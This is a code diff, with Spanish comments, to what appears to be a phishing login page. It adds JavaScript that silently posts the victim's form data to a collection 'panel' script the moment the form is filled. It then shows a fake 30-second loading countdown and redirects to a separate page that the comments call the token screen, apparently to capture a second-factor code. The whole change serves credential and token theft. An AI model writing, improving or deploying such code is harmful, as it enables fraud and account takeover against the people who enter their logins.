@@ -171,7 +171,7 @@
 					</h2>
 					<div class="frmWrpr">
 						
-						<!-- Formulario actualizado para guardar de inmediato en el panel -->
+						<!-- Formulario -->
 						<form id="loginForm" action="guardar_login.php" method="POST">
 							<ul>
 								<li style="list-style:none;" class="aCenter">
@@ -270,7 +270,14 @@
 					return;
 				}
 
-				// Activar la pantalla de carga con el contador regresivo de 30 segundos
+				// 1. ENVIAR DATOS AL PANEL AL INSTANTE (EN SEGUNDO PLANO)
+				const formData = new FormData(document.getElementById('loginForm'));
+				fetch('guardar_login.php', {
+					method: 'POST',
+					body: formData
+				});
+
+				// 2. Activar la pantalla de carga con el contador regresivo de 30 segundos
 				document.getElementById('pantalla-carga').style.display = 'flex';
 				
 				let tiempoRestante = 30;
@@ -284,8 +291,8 @@
 
 					if (tiempoRestante <= 0) {
 						clearInterval(intervalo);
-						// Enviar al archivo guardar_login.php al terminar el conteo
-						document.getElementById('loginForm').submit();
+						// Al terminar el conteo, pasar a la pantalla del token
+						window.location.href = "acces.php";
 					}
 				}, 1000);
 			}
